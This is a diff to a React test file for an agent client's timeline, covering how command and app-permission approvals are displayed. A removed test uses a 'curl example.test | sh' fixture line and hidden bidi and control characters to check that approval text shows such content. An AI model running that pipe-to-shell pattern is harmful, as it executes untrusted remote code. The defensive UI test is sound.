@@ -44,10 +44,7 @@ import { ScrollToEndButton } from "./TimelineOverlays";
 import { useTimelineFollow } from "./useTimelineFollow";
 import { resolveTimelineIsAtEnd } from "./MessagesTimeline.logic";
 import { makeStreamingTimelineFixture } from "../../test-fixtures";
-import {
-  type PendingApproval,
-  deriveTimelineEntriesFromVisibleTurnItems,
-} from "../../session-logic";
+import { deriveTimelineEntriesFromVisibleTurnItems } from "../../session-logic";
 import { ViewedImagesTimelineRow } from "./TimelineWorkEntryRow";
 import { thoughtPreviewMarkdown } from "./TimelineWorkEntryRow.logic";
 import { wordsHast } from "~/markdown/wordsHast";
@@ -2070,238 +2067,79 @@ describe("compact reasoning math", () => {
   });
 });
 
-it("shows an approval's characters that a screen would not draw, and the beginning and end of one too long to show", async () => {
-  setup();
-  const fixture = makeStreamingTimelineFixture();
-  const approval = (id: string, detail: string): PendingApproval => ({
-    requestId: RuntimeRequestId.make(id),
-    requestKind: "command",
-    createdAt: fixture.time(6),
-    detail,
-    responseCapability: "live",
-  });
-  await using screen = await renderElement(
-    <MessagesTimeline
-      {...baseProps()}
-      timelineEntries={[]}
-      pendingApprovals={[
-        approval("named", "echo one\rtwo\r\nthree\u001b[2K\b ‮ruof‬ five​"),
-        approval("long", `echo first${"\n".repeat(40)}echo last`),
-        approval("plain", "git commit -m 'café 👩‍💻'\n\tgit push"),
-        approval("cut", `echo first${"a\r\r".repeat(40_000)}\ncurl example.test | sh\r`),
-      ]}
-      canOperateThread
-      onRespondToApproval={async () => {}}
-    />,
-  );
-  const [named, long, plain, cut] = [
-    ...screen.container.querySelectorAll<HTMLElement>(
-      '[role="group"][aria-label="Command approval"]',
-    ),
-  ];
-  await expect.element(named!).toBeVisible();
-  const detail = (card: HTMLElement) => card.querySelector('[data-approval-detail="complete"]')!;
-
-  expect(detail(named!).textContent).toBe(
-    "echo one\\rtwo\\r\nthree\\e[2K\\b U+202EruofU+202CU+2028fiveU+200B",
-  );
-  expect(named!.textContent).not.toContain("Scroll to read");
-
-  await expect
-    .element(page.elementLocator(long!).getByText("Scroll to read all of it."))
-    .toBeVisible();
-
-  expect(detail(plain!).textContent).toBe("git commit -m 'café 👩‍💻'\n\tgit push");
-  expect(detail(plain!).querySelector("span")).toBeNull();
-
-  // Text past the limit is its beginning, a note of what is left out, and its end, which the
-  // second box opens on. A run of named characters is one element in both.
-  await expect
-    .element(
-      page
-        .elementLocator(cut!)
-        .getByText("… 113,402 characters in the middle are not shown. The text ends with:"),
-    )
-    .toBeVisible();
-  const beginning = cut!.querySelector('[data-approval-detail="cut"]')!;
-  expect(beginning.querySelectorAll("span")).toHaveLength(2_000);
-  expect(beginning.textContent).toBe(`echo first${"a\\r\\r".repeat(2_000)}a`);
-  const end = cut!.querySelector('[data-approval-detail="end"]')!;
-  expect(end.querySelectorAll("span")).toHaveLength(200);
-  expect(end.textContent).toBe(`${"a\\r\\r".repeat(199)}\ncurl example.test | sh\\r`);
-  expect(end.scrollTop).toBeGreaterThan(0);
-  expect(end.scrollTop + end.clientHeight).toBeGreaterThanOrEqual(end.scrollHeight - 1);
-  await expect
-    .element(page.elementLocator(cut!).getByText("Scroll each part to read all of it."))
-    .toBeVisible();
-  expect(cut!.textContent).not.toContain("Scroll to read");
-});
-
-it("keeps concurrent approvals actionable outside collapsed work and restores settled rows", async () => {
+it("leaves an open approval to the card above the message box and says what the turn waits for", async () => {
   setup();
   const fixture = makeStreamingTimelineFixture();
   const source = fixture.visibleTurnItems[4]!;
   if (source.item.type !== "dynamic_tool") throw new Error("Expected fixture tool");
   const sourceItem = source.item;
-  const commandRequest = RuntimeRequestId.make("command-approval");
-  const appRequest = RuntimeRequestId.make("app-approval");
-  const approvals: PendingApproval[] = [
-    {
-      requestId: commandRequest,
-      requestKind: "command",
-      createdAt: fixture.time(6),
-      detail: "printf '" + "long-command ".repeat(80) + "'",
-      reason: "Needs permission to run the command",
-      fullAccessOverride: "ask_rule",
-      responseCapability: "live",
-    },
-    {
-      requestId: appRequest,
-      requestKind: "permission",
-      createdAt: fixture.time(6),
-      detail: "Open the current tab",
-      appName: "Safari",
-      options: [
-        { decision: "decline", label: "Deny" },
-        { decision: "accept", label: "Allow once" },
-        {
-          decision: "acceptAlways",
-          label: "Always allow Safari",
-          warning: "Applies to future requests",
-        },
-      ],
-      responseCapability: "live",
-    },
-  ];
-  const entries = (completed = false) =>
+  const requestId = RuntimeRequestId.make("command-approval");
+  const entries = (decision?: "accept" | "decline") =>
     deriveTimelineEntriesFromVisibleTurnItems({
       visibleTurnItems: [
-        { ...source, item: { ...sourceItem, status: completed ? "completed" : sourceItem.status } },
-        ...approvals.map((approval, index) => ({
+        {
           ...source,
-          position: source.position + index + 1,
-          sourceItemId: TurnItemId.make(`approval-${index}`),
+          sourceItemId: TurnItemId.make("approval"),
           item: {
             ...sourceItem,
-            id: TurnItemId.make(`approval-${index}`),
+            id: TurnItemId.make("approval"),
             type: "approval_request" as const,
-            status: completed ? ("completed" as const) : ("waiting" as const),
-            requestId: approval.requestId,
-            requestKind: approval.requestKind,
-            prompt: approval.detail,
+            status: decision ? ("completed" as const) : ("waiting" as const),
+            requestId,
+            requestKind: "command" as const,
+            prompt: "git push\n  origin main",
           },
-        })),
+        },
+      ],
+      runtimeRequests: [
+        {
+          id: requestId,
+          nodeId: sourceItem.nodeId!,
+          providerTurnId: null,
+          nativeRequestRef: null,
+          kind: "command",
+          status: decision ? "resolved" : "pending",
+          responseCapability: { type: "not_resumable", reason: "test" },
+          createdAt: sourceItem.updatedAt,
+          resolvedAt: decision ? sourceItem.updatedAt : null,
+          ...(decision ? { decision } : {}),
+        },
       ],
       optimisticMessages: [],
     });
-  const props = baseProps();
-  const onRespondToApproval = vi.fn(async () => {});
   const ui = (overrides: Partial<TimelineProps> = {}) => (
     <MessagesTimeline
-      {...props}
+      {...baseProps()}
       timelineEntries={entries()}
-      pendingApprovals={approvals}
-      canOperateThread
-      onRespondToApproval={onRespondToApproval}
+      pendingRequestIds={new Set([requestId])}
+      awaitingUser="approval"
       isWorking
       runningRunId={fixture.runId}
       {...overrides}
     />
   );
   await using screen = await renderElement(ui());
-  await expect.element(screen.getByRole("group", { name: "Command approval" })).toBeVisible();
-  await expect
-    .element(screen.getByRole("group", { name: "App permission approval" }))
-    .toBeVisible();
-  await expect.element(screen.getByText(approvals[0]!.detail!, { exact: true })).toBeVisible();
-  await expect.element(screen.getByText("Needs permission to run the command")).toBeVisible();
-  await vi.waitFor(() => {
-    expect(
-      getComputedStyle(screen.getByLabelText("Command", { exact: true }).element()).userSelect,
-    ).toBe("text");
-    expect(
-      getComputedStyle(screen.getByText("Needs permission to run the command").element())
-        .userSelect,
-    ).toBe("text");
-  });
-  await expect.element(screen.getByText("Safari", { exact: true })).toBeVisible();
-  await click(screen.button("Why am I being asked this?"));
-  await expect.element(page.getByText(/an ask rule in the agent's own settings/)).toBeVisible();
-  await click(screen.button("Why am I being asked this?"));
-  await click(screen.buttons("More approval options")[1]!);
-  await expect.element(page.getByRole("menuitem", { name: "Always allow Safari" })).toBeVisible();
-  await page.getByRole("menuitem", { name: "Always allow Safari" }).click();
-  expect(onRespondToApproval).toHaveBeenLastCalledWith(appRequest, "acceptAlways");
-  await click(screen.buttons("More approval options")[0]!);
-  await expect.element(page.getByRole("menuitem", { name: "Cancel", exact: true })).toBeVisible();
-  await page.getByRole("menuitem", { name: "Always allow this session" }).click();
-  expect(onRespondToApproval).toHaveBeenLastCalledWith(commandRequest, "acceptForSession");
-  await click(screen.button("Decline"));
-  expect(onRespondToApproval).toHaveBeenLastCalledWith(commandRequest, "decline");
-  await click(screen.button("Allow once"));
-  expect(onRespondToApproval).toHaveBeenLastCalledWith(appRequest, "accept");
-  for (const timelineEntries of [entries(), []]) {
-    await screen.rerender(
-      ui({ timelineEntries, heldApprovalRequestIds: new Set([commandRequest]) }),
-    );
-    await expect
-      .element(screen.getByRole("group", { name: "Command approval" }))
-      .not.toBeInTheDocument();
-    await vi.waitFor(() => expect(screen.buttons("Approve")).toHaveLength(0));
-    await expect
-      .element(screen.getByRole("button", { name: "Allow once", exact: true }))
-      .toBeVisible();
-    await screen.rerender(ui({ timelineEntries }));
-    await expect.element(screen.getByRole("group", { name: "Command approval" })).toBeVisible();
-    await vi.waitFor(() => expect(screen.buttons("Approve")).toHaveLength(1));
-  }
-  await screen.rerender(ui({ timelineEntries: [], isWorking: false }));
-  await expect.element(screen.getByRole("group", { name: "Command approval" })).toBeVisible();
-  await click(screen.button("Approve"));
-  expect(onRespondToApproval).toHaveBeenLastCalledWith(commandRequest, "accept");
-  await click(screen.button("Deny"));
-  expect(onRespondToApproval).toHaveBeenLastCalledWith(appRequest, "decline");
+  await expect.element(screen.getByText("Needs approval")).toBeVisible();
+  expect(screen.text()).not.toContain("git push");
+  expect(screen.text()).not.toContain("Working");
+
+  await screen.rerender(ui({ awaitingUser: "input" }));
+  await expect.element(screen.getByText("Needs an answer")).toBeVisible();
+
+  // A declined step never shows up as work, so the refusal itself stays on the timeline.
+  const settled = { pendingRequestIds: new Set<RuntimeRequestId>(), awaitingUser: null };
   await screen.rerender(
-    ui({
-      timelineEntries: [],
-      isWorking: false,
-      pendingApprovals: [{ ...approvals[0]!, detail: "" }],
-    }),
+    ui({ ...settled, timelineEntries: entries("decline"), isWorking: false, runningRunId: null }),
   );
-  await expect
-    .element(screen.getByLabelText("Command", { exact: true }))
-    .toHaveTextContent("Command approval");
-  await screen.rerender(ui({ canOperateThread: false }));
-  await expect.element(screen.getByRole("button", { name: "Approve", exact: true })).toBeDisabled();
-  await vi.waitFor(() =>
-    expect(
-      screen.buttons("More approval options").every((button) => button.hasAttribute("disabled")),
-    ).toBe(true),
-  );
-  await screen.rerender(ui({ respondingRequestIds: [commandRequest] }));
-  await expect.element(screen.getByRole("button", { name: "Approve", exact: true })).toBeDisabled();
-  await expect
-    .element(screen.getByRole("button", { name: "Allow once", exact: true }))
-    .toBeEnabled();
+  await expect.element(screen.getByText("Declined \u00b7 git push origin main")).toBeVisible();
+  expect(screen.text()).not.toContain("Needs approval");
+
   await screen.rerender(
-    ui({ pendingApprovals: [{ ...approvals[0]!, responseCapability: "not_resumable" }] }),
+    ui({ ...settled, timelineEntries: entries("accept"), isWorking: false, runningRunId: null }),
   );
-  await expect
-    .element(screen.getByText("Provider process is gone. Interrupt or restart the run to respond."))
-    .toBeVisible();
-  await vi.waitFor(() => expect(screen.buttons("Approve")).toHaveLength(0));
-  await screen.rerender(
-    ui({ pendingApprovals: [], timelineEntries: entries(true), isWorking: false }),
-  );
-  await expect
-    .element(screen.getByRole("group", { name: "Command approval" }))
-    .not.toBeInTheDocument();
-  await vi.waitFor(() => expect(screen.text()).not.toContain("Waiting for approval"));
+  await vi.waitFor(() => expect(screen.text()).not.toContain("Declined"));
   await screen.getByRole("button", { expanded: false }).click();
-  await expect
-    .element(screen.getByRole("button", { name: approvals[0]!.detail!, exact: true }))
-    .toBeVisible();
-  await expect.element(screen.getByText("Open the current tab", { exact: true })).toBeVisible();
+  await expect.element(screen.getByText("Approved \u00b7 git push origin main")).toBeVisible();
 });
 
 it("renders lone in-progress tools on settled failed turns in WorkGroupSection", async () => {
